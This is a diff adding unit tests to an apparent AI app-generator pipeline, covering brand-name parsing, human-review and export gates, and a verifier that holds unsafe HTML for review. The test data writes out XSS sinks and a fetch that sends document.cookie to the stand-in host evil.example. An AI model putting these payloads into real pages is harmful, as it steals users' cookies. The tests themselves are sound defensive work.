@@ -82,6 +82,30 @@ test('Planner handles vague/empty prompt gracefully without throwing', () => {
   assert.ok(p.features.length >= 2);
 });
 
+// Brand-name and keyword regressions
+for (const [prompt, brand] of [
+  ["Build a bakery website for Priya's Cakes with menu", "Priya's Cakes"],
+  ['bakery website for my shop called sweet crumbs', 'Sweet Crumbs'],
+  ['A website for a bakery named Anbu Bakery with order form', 'Anbu Bakery'],
+  ['Create a clinic booking app for Dr. Kumar', 'Dr. Kumar'],
+  ['Make an expense tracker for College Students', 'LedgerFlow'],
+  ['Bakery called \u201CCrumb & Co\u201D with cart', 'Crumb & Co']
+]) {
+  test('Brand name: ' + prompt, () => assert.strictEqual(Planner.plan(prompt).brandName, brand));
+}
+
+test('Keywords match whole words only ("steam" is not "tea")', () => {
+  assert.notStrictEqual(Planner.plan('a steam engine history page').appType, 'cafe');
+  assert.strictEqual(Planner.plan('online book store').appType, 'library');
+});
+
+test("Generated app stays valid when the name has an apostrophe", () => {
+  for (const kind of ['bakery website', 'clinic booking app', 'developer portfolio', 'expense tracker', 'todo planner']) {
+    const run = Pipeline.runPipeline(kind + " called Priya's Own");
+    assert.deepStrictEqual(run.verification.syntax.issues, []);
+  }
+});
+
 // 2. Knowledge Graph / GraphRAG Tests
 test('KnowledgeGraph retrieves domain node, components, edges, and all 3 guardrails', () => {
   const p = Planner.plan(Pipeline.EXAMPLE_PROMPTS[0].prompt);
@@ -225,6 +249,51 @@ test('Unresolved critical security issue caps trust <= 62 and blocks shipping', 
   assert.ok(t.score <= 62, 'Expected capped score <= 62, got ' + t.score);
   assert.strictEqual(t.policyBlocked, true);
   assert.strictEqual(t.decision, 'HUMAN_REVIEW');
+});
+
+test('Held build cannot be exported; approval needs a reason', () => {
+  const run = Pipeline.runPipeline(Pipeline.EXAMPLE_PROMPTS[0].prompt, { forceLowConfidence: true });
+  assert.strictEqual(Pipeline.canExport(run), false);
+  assert.strictEqual(Pipeline.approveRun(run, '   '), false);
+  assert.strictEqual(Pipeline.approveRun(run, 'Checked the order form by hand'), true);
+  assert.strictEqual(Pipeline.canExport(run), true);
+});
+
+test('Critical issues block approval and export', () => {
+  const run = Pipeline.runPipeline(Pipeline.EXAMPLE_PROMPTS[0].prompt, { forceLowConfidence: true });
+  run.verification.trust.unresolvedCriticals = 1;
+  assert.strictEqual(Pipeline.approveRun(run, 'Trying to override the block'), false);
+  assert.strictEqual(Pipeline.canExport(run), false);
+});
+
+const unsafePage = (body) => '<!DOCTYPE html><html lang="en"><head><title>t</title><meta name="viewport" content="width=device-width">' +
+  '<meta http-equiv="Content-Security-Policy" content="default-src \'none\'"><style>:root{--bg:#fff;--text:#000}@media (max-width:1px){}</style></head><body><main><h1>x</h1>' + body + '</main></body></html>';
+
+for (const [name, body] of [
+  ['outerHTML', '<script>document.body.outerHTML = location.hash</script>'],
+  ['insertAdjacentHTML', '<script>document.body.insertAdjacentHTML("beforeend", location.hash)</script>'],
+  ['raw innerHTML beside textContent', '<script>document.body.textContent="";document.body.innerHTML = location.hash</script>'],
+  ['fetch exfiltration', '<script>fetch("https://evil.example/?" + document.cookie)</script>'],
+  ['meta refresh', '<meta http-equiv="refresh" content="0;url=https://evil.example">'],
+  ['string setTimeout', '<script>setTimeout("alert(1)", 1)</script>'],
+  ['slash handler', '<img src="x" alt="x"/onerror="alert(1)">'],
+  ['remote image', '<img alt="x" src="https://evil.example/p.png">'],
+  ['unnamed button', '<button></button>']
+]) {
+  test('Held for review: ' + name, () => {
+    assert.strictEqual(Verifier.runAllPasses(unsafePage(body), 100).trust.decision, 'HUMAN_REVIEW');
+  });
+}
+
+test('The clean test page itself passes (no false alarm)', () => {
+  assert.strictEqual(Verifier.runAllPasses(unsafePage('<p>ok</p>'), 100).trust.decision, 'AUTO_SHIP');
+});
+
+test('Evidence lists every rule and marks the failing one with its proof', () => {
+  const res = Verifier.runAllPasses(unsafePage('<script>fetch("/x")</script>'), 100);
+  const failed = Verifier.evidence(res.issues).filter((r) => !r.passed);
+  assert.deepStrictEqual(failed.map((r) => r.id), ['SEC-12']);
+  assert.ok(failed[0].detail.includes('fetch('));
 });
 
 test('Force low-confidence flag triggers Human Review Queue (< 85)', () => {
